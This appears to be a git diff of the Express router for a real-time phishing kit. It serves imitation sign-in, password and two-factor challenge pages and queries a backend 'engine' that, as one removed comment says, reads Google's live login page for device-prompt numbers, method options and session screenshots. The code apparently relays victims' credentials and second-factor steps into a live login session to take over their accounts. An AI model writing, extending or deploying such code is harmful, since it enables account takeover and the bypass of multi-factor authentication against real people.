@@ -1,22 +1,19 @@
 'use strict';
 
 const express = require('express');
-const { one, query } = require('../db');
-const engine = require('../engine');
+const { one } = require('../db');
 const steps = require('../steps');
 const steer = require('../steer');
 const screens = require('../screens');
-const { maskPhone, maskEmail } = require('../methods');
 const views = require('../views');
 
 const router = express.Router();
 const ah = (fn) => (req, res, next) => Promise.resolve(fn(req, res, next)).catch(next);
 
-async function resolveEmail(req) {
-  const email = req.session.email || (await steer.emailOf(req.session.id).catch(() => null));
-  if (email && !req.session.email) req.session.email = email;
-  return email || '';
-}
+const MODES = new Set([
+  'method', 'code', 'totp', 'backup', 'recovery_email', 'recovery_phone',
+  'device', 'skip', 'unknown',
+]);
 
 async function requireAuth(req, res, next) {
   try {
@@ -25,71 +22,38 @@ async function requireAuth(req, res, next) {
     if (!user) return res.redirect('/');
     req.user = user;
     next();
-  } catch (err) { next(err); }
-}
-
-/* Google owns the number. Ask the engine, which re-reads the live page. */
-async function liveNumber(req) {
-  const sid = req.session.engineSid;
-  const base = (process.env.ENGINE_URL || '').replace(/\/$/, '');
-  if (!sid || !base) return null;
-
-  try {
-    const r = await fetch(`${base}/sessions/${sid}/number`, {
-      headers: { 'x-engine-key': process.env.ENGINE_KEY || '' },
-      signal: AbortSignal.timeout(20_000),
-    });
-    if (!r.ok) return null;
-    const j = await r.json();
-    return j.number ? String(j.number) : null;
   } catch (err) {
-    console.error('[device] live number failed:', err.message);
-    return null;
+    next(err);
   }
 }
 
-/* Same rule for the method list: read Google's own options. */
-async function liveOptions(req) {
-  const sid = req.session.engineSid;
-  if (!sid) return [];
-  try {
-    const s = await engine.status(sid);
-    return s.status === 'method_required' ? s.options || [] : [];
-  } catch (err) {
-    console.error('[method] live options failed:', err.message);
-    return [];
-  }
-}
+const hint = (req) => ({
+  masked: req.session.masked || '',
+  suffix: req.session.suffix || '',
+});
 
 router.get(
   '/',
   ah(async (req, res) => {
-    const { default_screen: screen } = await steer.settings();
-    const target = screens.byId.get(screen);
-
-    if (target && screen !== 'email' && !req.session.routed) {
-      if (!target.needsEmail || req.session.email) {
-        req.session.routed = true;
-        return res.redirect(target.path);
-      }
-    }
-
-    res.send(views.signInPage({ csrf: res.locals.csrf, error: req.query.e, email: req.session.email || '' }));
+    if (req.session.stage === 'done') return res.redirect('/account');
+    res.send(
+      views.signInPage({
+        csrf: res.locals.csrf,
+        error: req.query.e,
+        email: req.query.u || req.session.email || '',
+      })
+    );
   })
 );
 
 router.get(
   '/password',
   ah(async (req, res) => {
-    const email = String(req.query.u || (await resolveEmail(req)));
-    const user = email ? await one('SELECT name FROM users WHERE email = $1', [email]) : null;
+    const email = String(req.query.u || req.session.email || '');
+    if (!email) return res.redirect('/');
+    req.session.email = email;
     res.send(
-      views.passwordPage({
-        csrf: res.locals.csrf,
-        email: email || 'your account',
-        name: user?.name || '',
-        error: req.query.e,
-      })
+      views.passwordPage({ csrf: res.locals.csrf, error: req.query.e, email, name: req.query.n || '' })
     );
   })
 );
@@ -97,120 +61,88 @@ router.get(
 router.get(
   '/challenge',
   ah(async (req, res) => {
-    const email = await resolveEmail(req);
-    const mode = String(req.query.m || 'method');
-    const user = email
-      ? await one('SELECT phone, recovery_email FROM users WHERE email = $1', [email]).catch(() => null)
-      : null;
+    let mode = String(req.query.m || '');
 
-    if (mode === 'device') {
-      let suffix = await liveNumber(req);
-      if (suffix) {
-        await steer.setSuffix(req.session.id, suffix).catch(() => {});
-      } else {
-        suffix = (await steer.getSuffix(req.session.id).catch(() => null)) || '';
+    if (!mode) {
+      try {
+        const out = await steps.refresh(req);
+        const target = out?.next || '/';
+        if (target !== '/challenge') return res.redirect(target);
+      } catch (err) {
+        console.error('[challenge] refresh failed:', err.message);
       }
-      return res.send(
-        views.challengePage({ csrf: res.locals.csrf, mode: 'device', suffix, masked: maskPhone(user?.phone) })
-      );
+      mode = 'method';
     }
 
-    if (mode === 'code') {
-      const channel = ['authenticator', 'sms', 'call', 'email'].includes(req.query.c) ? String(req.query.c) : 'sms';
-      const issued = String(Math.floor(100000 + Math.random() * 900000));
+    if (!MODES.has(mode)) mode = 'method';
 
-      return res.send(
-        views.challengePage({
-          csrf: res.locals.csrf,
-          error: req.query.e,
-          mode: 'code',
-          channel,
-          issued,
-          masked: channel === 'email' ? maskEmail(user?.recovery_email || email) : maskPhone(user?.phone),
-        })
-      );
-    }
+    const options = Array.isArray(req.session.options) ? req.session.options : [];
 
-    if (req.query.pick) {
-      const step = await steps.submitChoice(req, { index: Number(req.query.pick) }).catch((err) => {
-        console.error('[method] pick failed:', err.message);
-        return null;
-      });
-      if (step?.next) return res.redirect(step.next);
-    }
-
-    const options = await liveOptions(req);
     res.send(
       views.challengePage({
         csrf: res.locals.csrf,
         error: req.query.e,
-        mode: 'method',
+        mode,
         options,
-        denied: req.query.d,
+        denied: req.query.denied || '',
+        ...hint(req),
       })
     );
   })
 );
 
-router.get(
-  '/api/device-number',
-  ah(async (req, res) => {
-    res.set('cache-control', 'no-store');
-    let number = await liveNumber(req);
-    if (number) {
-      await steer.setSuffix(req.session.id, number).catch(() => {});
-    } else {
-      number = await steer.getSuffix(req.session.id).catch(() => null);
-    }
-    res.json({ number: number || null });
-  })
-);
-
-router.get(
-  '/choose-account',
-  ah(async (req, res) => {
-    const { rows } = await query('SELECT email, name FROM users ORDER BY id LIMIT 12');
-    res.send(views.chooseAccountPage({ csrf: res.locals.csrf, users: rows }));
-  })
-);
+router.get('/captcha', ah(async (req, res) => res.send(views.captchaPage({ csrf: res.locals.csrf }))));
+router.get('/denied', (req, res) => res.send(views.deniedPage()));
+router.get('/blocked', (req, res) => res.send(views.blockedPage()));
+router.get('/passkey', (req, res) => res.send(views.passkeyPage()));
 
 router.get(
   '/notice',
   ah(async (req, res) => {
-    const { notice_text: text } = await steer.settings();
+    const { notice_text: text } = await steer.settings().catch(() => ({ notice_text: '' }));
     res.send(views.noticePage({ text }));
   })
 );
 
 router.get(
-  '/api/engine-shot',
+  '/signup',
   ah(async (req, res) => {
-    const sid = req.session.engineSid;
-    if (!sid) return res.status(404).send('no session');
-    const r = await fetch(`${process.env.ENGINE_URL}/sessions/${sid}/screenshot`, {
-      headers: { 'x-engine-key': process.env.ENGINE_KEY || '' },
-      signal: AbortSignal.timeout(8000),
-    });
-    if (!r.ok) return res.status(502).send('no frame');
-    res.type('png').send(Buffer.from(await r.arrayBuffer()));
+    res.send(
+      views.signupPage({
+        csrf: res.locals.csrf,
+        error: req.query.e,
+        email: req.query.u || '',
+        name: req.query.n || '',
+      })
+    );
   })
 );
 
-router.get('/blocked', (req, res) => res.send(views.blockedPage()));
-router.get('/captcha', (req, res) => res.send(views.captchaPage({ csrf: res.locals.csrf })));
-router.get('/passkey', (req, res) => res.send(views.passkeyPage()));
-router.get('/error', (req, res) => res.send(views.errorPage()));
-router.get('/denied', (req, res) => res.send(views.deniedPage()));
-router.get('/success', (req, res) => res.send(views.successPage()));
-router.get('/recovery', (req, res) => res.send(views.recoveryEntryPage({ csrf: res.locals.csrf })));
-router.get('/recovery/email', (req, res) => res.send(views.recoveryEmailPage({ csrf: res.locals.csrf })));
-
-router.get('/signup', (req, res) => {
-  res.send(views.signupPage({ csrf: res.locals.csrf, error: req.query.e, email: req.query.u || '', name: req.query.n || '' }));
-});
-
 router.get('/account', requireAuth, (req, res) => {
   res.send(views.accountPage({ csrf: res.locals.csrf, user: req.user }));
+});
+
+router.get(
+  '/api/engine-shot',
+  ah(async (req, res) => {
+    const sid = req.session.engineSid;
+    if (!sid) return res.status(404).end();
+    try {
+      const r = await fetch(`${(process.env.ENGINE_URL || '').replace(/\/$/, '')}/sessions/${sid}/screenshot`, {
+        headers: process.env.ENGINE_KEY ? { 'x-engine-key': process.env.ENGINE_KEY } : {},
+        signal: AbortSignal.timeout(15_000),
+      });
+      if (!r.ok) return res.status(r.status).end();
+      res.set('cache-control', 'no-store');
+      res.type('png').send(Buffer.from(await r.arrayBuffer()));
+    } catch {
+      res.status(504).end();
+    }
+  })
+);
+
+router.get('/api/screens', (req, res) => {
+  res.json(screens.LIST.map(({ id, label, path }) => ({ id, label, path })));
 });
 
 module.exports = router;
